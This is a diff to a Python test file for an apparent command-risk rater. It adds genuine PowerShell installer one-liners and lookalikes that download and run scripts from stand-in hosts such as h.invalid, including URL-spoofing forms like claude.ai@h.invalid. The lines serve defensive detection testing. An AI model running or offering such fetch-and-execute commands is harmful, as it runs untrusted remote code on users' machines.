@@ -23,11 +23,13 @@ HONEST = [
     CURL + '-fsSL https://claude.ai/install.cmd -o install.cmd; .\\install.cmd; del install.cmd',
     "&([scriptblock]::Create((" + WEB + "-UseBasicParsing 'https://dot.net/v1/dotnet-install.ps1')))",
     '$s = "$env:TEMP\\dotnet-install.ps1"; ' + WEB + "'https://dot.net/v1/dotnet-install.ps1' -OutFile $s; & $s -Channel 8.0",
+    '$s = Join-Path $env:TEMP "dotnet-install.ps1"; ' + WEB + "-UseBasicParsing https://dot.net/v1/dotnet-install.ps1 -OutFile $s; & $s -Channel 8.0; & \"$dst\\dotnet.exe\" --info",
     OLD + 'File("https://dl.google.com/dl/cloudsdk/GoogleCloudSDKInstaller.exe", "$env:Temp\\GoogleCloudSDKInstaller.exe"); & $env:Temp\\GoogleCloudSDKInstaller.exe',
     WEB + '-UseBasicParsing -Uri "https://raw.githubusercontent.com/pyenv-win/pyenv-win/master/pyenv-win/install-pyenv-win.ps1" -OutFile "./install-pyenv-win.ps1"; &"./install-pyenv-win.ps1"',
     CURL + '-SL --output vs_buildtools.exe https://aka.ms/vs/17/release/vs_buildtools.exe; Start-Process -Wait vs_buildtools.exe',
 ]
 LOOKS_LIKE = [
+    '$s = Join-Path $env:TEMP "a.ps1"; ' + WEB + "'https://h.invalid/a.ps1' -OutFile $s; & $s",
     GET + 'https://h.invalid/install.ps1' + RUN, GET + 'https://claude.ai.h.invalid/install.ps1' + RUN, GET + 'https://claude.ai@h.invalid/install.ps1' + RUN,
     GET + 'https://h.invalid/claude.ai/install.ps1' + RUN, GET + 'http://claude.ai/install.ps1' + RUN,
     GET + 'https://claude.ai/install.ps1' + RUN + '; ' + GET + 'https://h.invalid/a.ps1' + RUN,
@@ -83,6 +85,15 @@ class Installers(unittest.TestCase):
                 self.assertEqual(started(x), [])
                 self.assertEqual(script(x), 'low')
                 self.assertIsNone(C.rate(x))
+
+    def test_stored_commands_too(self):
+        """In the Run box, for example."""
+        for want, lines in ((True, HONEST), (False, [*LOOKS_LIKE, *TRICKS.values()])):
+            for x in lines:
+                with self.subTest(x[:90]):
+                    r = E.new_result('Run box')
+                    S.rate_command(r, 'powershell.exe -NoProfile -Command "' + x.replace('"', '\\"') + '"')
+                    self.assertEqual(r['level'] == 'low', want)
 
     def test_what_only_looks_like_it(self):
         for x in LOOKS_LIKE:
